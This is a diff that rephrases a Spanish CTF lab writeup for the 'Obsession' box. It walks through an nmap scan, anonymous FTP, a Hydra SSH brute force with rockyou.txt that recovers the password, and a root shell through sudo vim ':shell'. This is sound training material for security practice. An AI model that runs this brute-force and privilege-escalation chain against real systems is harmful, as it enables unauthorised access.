@@ -1,33 +1,35 @@
-# Obsession — Writeup
+
+**IP objetivo:** `172.17.0.2`
 
 ## 1. Reconocimiento (Nmap)
 
-Ip objetivo: 172.17.0.2
+Se realiza un escaneo rápido de puertos con el fin de identificar los servicios expuestos por el objetivo:
 
-Escaneo rápido de puertos:
+**Comando:**
 
-```
+```bash
 sudo nmap -T5 -sS -p- 172.17.0.2
 ```
 
-**Resultado:**
+Puertos encontrados:
 
-|Puerto|Servicio|
-|---|---|
-|21/tcp|ftp|
-|22/tcp|ssh|
-|80/tcp|http|
+- **21/tcp** — ftp
+- **22/tcp** — ssh
+- **80/tcp** — http
 
 ## 2. Enumeración web
 
-El servicio HTTP muestra una página inicial que enlaza a una segunda página. Nada relevante a simple vista, salvo un detalle interesante: **se repite el mismo nombre de usuario en todo el sitio**.
+El servicio HTTP muestra una página inicial que enlaza a una segunda página. No se encuentra nada relevante a simple vista, salvo un detalle interesante: se repite el mismo nombre de usuario en todo el sitio.
 
-![Primera pagina](Primera pagina.png)
-![Segunda pagina](Segunda pagina.png)
+![Primera_pagina](Primera_pagina.png)
+
+![Segunda_pagina](Segunda_pagina.png)
 
 ## 3. FTP anónimo
 
-El puerto FTP permite login anónimo:
+Se identifica que el servicio FTP permite el inicio de sesión anónimo:
+
+**Comando y salida:**
 
 ```
 ftp 172.17.0.2
@@ -43,7 +45,7 @@ Listado de archivos disponibles:
 -rw-r--r--    1 0        0             315 Jun 18  2024 pendientes.txt
 ```
 
-Se descargan ambos con `get`.
+Ambos archivos se descargan mediante el comando `get`.
 
 ### Contenido de `pendientes.txt`
 
@@ -66,17 +68,19 @@ Se descargan ambos con `get`.
 [22:36, 16/6/2024] Russoski: te lo dije, ya sabes que yo tengo buenos gustos para estas cosas xD, y sí buen training hoy
 ```
 
-Nada explotable directamente, pero se confirma el usuario **russoski** y una pista temática (el "video" mencionado).
+No se encuentra nada explotable directamente en estos archivos, pero se confirma la existencia del usuario **russoski**, así como una pista temática relacionada con el "video" mencionado en la conversación.
 
 ## 4. Fuerza bruta SSH (Hydra + SecLists)
 
-Con el usuario `russoski` confirmado, se ataca el puerto SSH:
+Con el usuario `russoski` confirmado, se ataca el servicio SSH:
 
-```
+**Comando:**
+
+```bash
 hydra -l russoski -P /usr/share/seclists/Passwords/Leaked-Databases/rockyou.txt ssh://172.17.0.2
 ```
 
-> Ruta de rockyou.txt si se instala vía `yay`: `/usr/share/seclists/Passwords/Leaked-Databases/rockyou.txt`
+> Ruta de `rockyou.txt` si se instala vía `yay`: `/usr/share/seclists/Passwords/Leaked-Databases/rockyou.txt`
 
 **Credenciales encontradas:**
 
@@ -87,48 +91,52 @@ password: iloveme
 
 ## 5. Acceso SSH
 
-```
+**Comando:**
+
+```bash
 ssh russoski@172.17.0.2
 ```
 
-Acceso concedido. No se encuentra nada relevante navegando el home del usuario, así que se revisan privilegios sudo.
+El acceso es concedido. No se encuentra nada relevante navegando el home del usuario, por lo que se procede a revisar los privilegios sudo asignados.
 
 ## 6. Escalada de privilegios
 
-```
+**Comando:**
+
+```bash
 sudo -l
 ```
 
-**Resultado:**
+**Salida:**
 
 ```
 User russoski may run the following commands on 33f2695f9de6:
     (root) NOPASSWD: /usr/bin/vim
 ```
 
-`vim` puede ejecutarse como root sin contraseña — vector clásico de GTFOBins.
+Se observa que `vim` puede ejecutarse como root sin contraseña, un vector de escalada clásico documentado en GTFOBins.
 
-Se ejecuta `sudo vim` y desde el editor:
+Se ejecuta `sudo vim` y, desde el editor, se abre una shell mediante el siguiente comando interno:
 
 ```
 :shell
 ```
 
-Esto abre una shell como **root**.
+Esto otorga acceso a una shell como **root**.
 
-## 7. Flag / Hallazgo final
+## 7. Hallazgo final
 
-Ya como root, se revisa el home de `russoski`:
+Ya con privilegios de root, se revisa el home de `russoski`:
+
+**Comando y salida:**
 
 ```
-root@33f2695f9de6:~# ls
+ls
 Video-Nagore-Fernandez.txt
 ```
 
-Archivo consistente con la pista dejada en el chat de FTP (la "ruta segura" donde Russoski guardaba el video).
+El archivo resulta consistente con la pista dejada en el chat de FTP: la "ruta segura" donde Russoski guardaba el video.
 
----
-
-## Recursos usados
+## Recursos
 
 - GTFOBins — vim: https://gtfobins.org/gtfobins/view/#shell
